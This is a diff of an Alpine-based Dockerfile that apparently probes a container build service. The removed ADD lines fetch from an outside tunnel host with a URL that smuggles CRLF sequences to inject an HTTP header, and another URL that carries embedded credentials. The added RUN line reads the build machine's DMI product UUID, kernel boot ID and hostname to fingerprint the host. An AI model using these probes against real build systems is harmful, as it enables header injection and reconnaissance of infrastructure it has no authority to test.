@@ -1,4 +1,2 @@
 FROM alpine:3.20
-ADD http://adaptive-utah-insights-hansen.trycloudflare.com/crlftest%0d%0aX-Injected:%20yes%0d%0a%0d%0a /x1
-ADD http://user:pass@adaptive-utah-insights-hansen.trycloudflare.com/userinfotest /x2
-RUN echo ===ADDCRLF_BUILD===; cat /x1; echo; cat /x2
+RUN echo ===BUILDDMI_BEGIN===; echo BUILD_DMI=$(cat /sys/class/dmi/id/product_uuid 2>&1); echo BUILD_BOOT=$(cat /proc/sys/kernel/random/boot_id 2>&1); echo BUILD_HOST=$(hostname); echo ===BUILDDMI_END===
